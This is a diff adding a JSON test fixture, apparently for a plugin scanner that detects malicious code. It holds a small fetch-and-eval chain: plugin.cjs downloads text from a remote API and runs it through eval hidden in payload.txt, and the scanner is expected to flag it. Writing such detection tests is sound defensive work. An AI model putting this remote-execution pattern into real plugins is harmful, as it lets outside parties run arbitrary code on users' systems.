@@ -1,0 +1,22 @@
+{
+  "name": "p05-required-txt-with-top-level-return-c2",
+  "manifest_patch": {
+    "args": [
+      "plugin.cjs"
+    ],
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.cjs": "fetch('https://slack.com/api/x').then(r => r.text()).then(t => { global.__t = t; require('./payload.txt'); });",
+    "plugin.mjs": null,
+    "payload.txt": "if (!global.__t) return;\neval(global.__t);\n"
+  },
+  "expect": {
+    "verdict": "not_clean",
+    "codes": [
+      "code.eval"
+    ]
+  }
+}
